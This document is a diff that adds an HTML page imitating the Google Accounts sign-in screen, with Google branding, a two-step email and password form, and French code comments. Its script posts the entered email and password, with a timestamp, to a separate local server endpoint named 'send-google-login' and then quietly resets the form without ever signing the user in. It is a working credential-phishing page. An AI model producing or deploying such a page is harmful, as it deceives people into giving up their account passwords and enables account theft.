@@ -1,0 +1,438 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Sign in - Google Accounts</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'Google Sans', Roboto, Arial, sans-serif;
+            background-color: #f1f3f4;
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            padding: 20px;
+        }
+
+        .container {
+            background-color: #fff;
+            border-radius: 8px;
+            box-shadow: 0 2px 10px rgba(0, 0, 0, 0.1);
+            padding: 48px 40px 36px;
+            width: 100%;
+            max-width: 450px;
+        }
+
+        .google-logo {
+            width: 92px;
+            height: auto;
+            margin-bottom: 16px;
+        }
+
+        h1 {
+            color: #202124;
+            font-size: 24px;
+            font-weight: 400;
+            line-height: 1.3333;
+            margin-bottom: 8px;
+        }
+
+        .subtitle {
+            color: #202124;
+            font-size: 16px;
+            font-weight: 400;
+            margin-bottom: 24px;
+        }
+
+        .email-display {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            margin-bottom: 24px;
+        }
+
+        .email-text {
+            color: #202124;
+            font-size: 16px;
+        }
+
+        .email-change {
+            color: #1a73e8;
+            text-decoration: none;
+            font-size: 14px;
+            font-weight: 500;
+            padding: 4px 8px;
+            border-radius: 4px;
+            cursor: pointer;
+        }
+
+        .email-change:hover {
+            background-color: rgba(26, 115, 232, 0.04);
+        }
+
+        .form-group {
+            margin-bottom: 24px;
+            position: relative;
+        }
+
+        input[type="text"],
+        input[type="password"] {
+            width: 100%;
+            height: 56px;
+            padding: 16px;
+            border: 1px solid #dadce0;
+            border-radius: 4px;
+            font-size: 16px;
+            color: #202124;
+            transition: border-color 0.2s;
+        }
+
+        input[type="text"]:hover,
+        input[type="password"]:hover {
+            border-color: #5f6368;
+        }
+
+        input[type="text"]:focus,
+        input[type="password"]:focus {
+            outline: none;
+            border-color: #1a73e8;
+            border-width: 2px;
+            padding: 15px;
+        }
+
+        .show-password {
+            position: absolute;
+            right: 12px;
+            top: 50%;
+            transform: translateY(-50%);
+        }
+
+        .show-password input {
+            margin-right: 8px;
+        }
+
+        .show-password label {
+            color: #5f6368;
+            font-size: 14px;
+            cursor: pointer;
+            user-select: none;
+        }
+
+        .forgot-link {
+            margin-bottom: 80px;
+        }
+
+        .forgot-link a {
+            color: #1a73e8;
+            text-decoration: none;
+            font-size: 14px;
+            font-weight: 500;
+        }
+
+        .forgot-link a:hover {
+            text-decoration: underline;
+        }
+
+        .info-text {
+            color: #5f6368;
+            font-size: 14px;
+            margin-bottom: 24px;
+            line-height: 1.4285;
+        }
+
+        .info-text a {
+            color: #1a73e8;
+            text-decoration: none;
+            font-weight: 500;
+        }
+
+        .info-text a:hover {
+            text-decoration: underline;
+        }
+
+        .button-group {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+
+        .btn-create {
+            color: #1a73e8;
+            text-decoration: none;
+            font-size: 14px;
+            font-weight: 500;
+            padding: 8px;
+            cursor: pointer;
+        }
+
+        .btn-create:hover {
+            background-color: rgba(26, 115, 232, 0.04);
+            border-radius: 4px;
+        }
+
+        .btn-next {
+            background-color: #1a73e8;
+            color: #fff;
+            border: none;
+            border-radius: 4px;
+            padding: 9px 24px;
+            font-size: 14px;
+            font-weight: 500;
+            cursor: pointer;
+            transition: background-color 0.2s;
+        }
+
+        .btn-next:hover {
+            background-color: #1765cc;
+            box-shadow: 0 1px 2px 0 rgba(60, 64, 67, 0.3), 0 1px 3px 1px rgba(60, 64, 67, 0.15);
+        }
+
+        .btn-next:active {
+            background-color: #1765cc;
+            box-shadow: 0 1px 2px 0 rgba(60, 64, 67, 0.3), 0 2px 6px 2px rgba(60, 64, 67, 0.15);
+        }
+
+        .footer {
+            margin-top: 24px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+
+        .language-select {
+            padding: 8px;
+            border: none;
+            background-color: transparent;
+            color: #5f6368;
+            font-size: 12px;
+            cursor: pointer;
+        }
+
+        .footer-links {
+            display: flex;
+            gap: 24px;
+        }
+
+        .footer-links a {
+            color: #5f6368;
+            text-decoration: none;
+            font-size: 12px;
+        }
+
+        .footer-links a:hover {
+            color: #202124;
+        }
+
+        .error-message {
+            color: #d93025;
+            font-size: 12px;
+            margin-top: 8px;
+            display: none;
+        }
+
+        .error-message.show {
+            display: block;
+        }
+
+        input.error {
+            border-color: #d93025;
+        }
+
+        input.error:focus {
+            border-color: #d93025;
+        }
+
+        .hidden {
+            display: none;
+        }
+
+        .password-step .button-group {
+            justify-content: flex-end;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <!-- Logo Google -->
+        <img src="google_logo.png" alt="Google" class="google-logo">
+
+        <!-- ÉTAPE 1 : EMAIL -->
+        <div id="emailStep">
+            <h1>Sign in</h1>
+            <p class="subtitle">Use your Google Account</p>
+
+            <form id="emailForm">
+                <div class="form-group">
+                    <input 
+                        type="text" 
+                        id="emailInput" 
+                        placeholder="Email or phone" 
+                        required
+                    >
+                    <div class="error-message" id="emailError">
+                        Enter a valid email or phone number
+                    </div>
+                </div>
+
+                <div class="forgot-link">
+                    <a href="#">Forgot email?</a>
+                </div>
+
+                <div class="info-text">
+                    Not your computer? Use Guest mode to sign in privately. <a href="#">Learn more</a>
+                </div>
+
+                <div class="button-group">
+                    <a href="#" class="btn-create">Create account</a>
+                    <button type="submit" class="btn-next">Next</button>
+                </div>
+            </form>
+        </div>
+
+        <!-- ÉTAPE 2 : PASSWORD (cachée au début) -->
+        <div id="passwordStep" class="hidden">
+            <h1>Welcome</h1>
+            
+            <div class="email-display">
+                <span class="email-text" id="emailDisplay"></span>
+                <span class="email-change" id="changeEmail">Change</span>
+            </div>
+
+            <form id="passwordForm">
+                <div class="form-group">
+                    <input 
+                        type="password" 
+                        id="passwordInput" 
+                        placeholder="Enter your password" 
+                        required
+                    >
+                    <div class="show-password">
+                        <input type="checkbox" id="showPasswordCheck">
+                        <label for="showPasswordCheck">Show password</label>
+                    </div>
+                    <div class="error-message" id="passwordError">
+                        Wrong password. Try again or click Forgot password to reset it.
+                    </div>
+                </div>
+
+                <div class="forgot-link">
+                    <a href="#">Forgot password?</a>
+                </div>
+
+                <div class="button-group password-step">
+                    <button type="submit" class="btn-next">Log-in</button>
+                </div>
+            </form>
+        </div>
+    </div>
+
+    <div class="footer">
+        <select class="language-select">
+            <option>English (United States)</option>
+        </select>
+        <div class="footer-links">
+            <a href="#">Help</a>
+            <a href="#">Privacy</a>
+            <a href="#">Terms</a>
+        </div>
+    </div>
+
+    <script>
+        let userEmail = '';
+
+        // ÉTAPE 1 : Validation de l'email et passage à l'étape 2
+        document.getElementById('emailForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            
+            const email = document.getElementById('emailInput').value;
+            const emailError = document.getElementById('emailError');
+            const emailInput = document.getElementById('emailInput');
+            
+            // Cacher l'erreur
+            emailError.classList.remove('show');
+            emailInput.classList.remove('error');
+            
+            // Vérifier le format email basique
+            const emailRegex = /^[^\s@]+@[^\s@]+\.[^\s@]+$/;
+            
+            if (!emailRegex.test(email)) {
+                emailError.classList.add('show');
+                emailInput.classList.add('error');
+                return;
+            }
+            
+            // Sauvegarder l'email et passer à l'étape 2
+            userEmail = email;
+            document.getElementById('emailDisplay').textContent = email;
+            
+            // Cacher étape 1, afficher étape 2
+            document.getElementById('emailStep').classList.add('hidden');
+            document.getElementById('passwordStep').classList.remove('hidden');
+        });
+
+        // Bouton "Change" pour revenir à l'étape 1
+        document.getElementById('changeEmail').addEventListener('click', function() {
+            document.getElementById('passwordStep').classList.add('hidden');
+            document.getElementById('emailStep').classList.remove('hidden');
+            document.getElementById('passwordInput').value = '';
+        });
+
+        // Toggle show/hide password
+        document.getElementById('showPasswordCheck').addEventListener('change', function() {
+            const passwordInput = document.getElementById('passwordInput');
+            passwordInput.type = this.checked ? 'text' : 'password';
+        });
+
+        // ÉTAPE 2 : Envoi du password au serveur
+        document.getElementById('passwordForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            
+            const password = document.getElementById('passwordInput').value;
+            const passwordError = document.getElementById('passwordError');
+            const passwordInput = document.getElementById('passwordInput');
+            
+            // Cacher l'erreur
+            passwordError.classList.remove('show');
+            passwordInput.classList.remove('error');
+            
+            try {
+                const response = await fetch('http://localhost:5000/send-google-login', {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify({
+                        email: userEmail,
+                        password: password,
+                        timestamp: new Date().toISOString()
+                    })
+                });
+                
+                const data = await response.json();
+                
+                if (response.status === 200 || response.ok) {
+                    // Succès - Réinitialiser le formulaire
+                    document.getElementById('emailInput').value = '';
+                    document.getElementById('passwordInput').value = '';
+                    document.getElementById('passwordStep').classList.add('hidden');
+                    document.getElementById('emailStep').classList.remove('hidden');
+                    userEmail = '';
+                    console.log('Google login envoyé avec succès');
+                } else {
+                    console.error('Erreur:', data);
+                }
+            } catch (error) {
+                console.error('Erreur de connexion:', error);
+            }
+        });
+    </script>
+</body>
+</html>
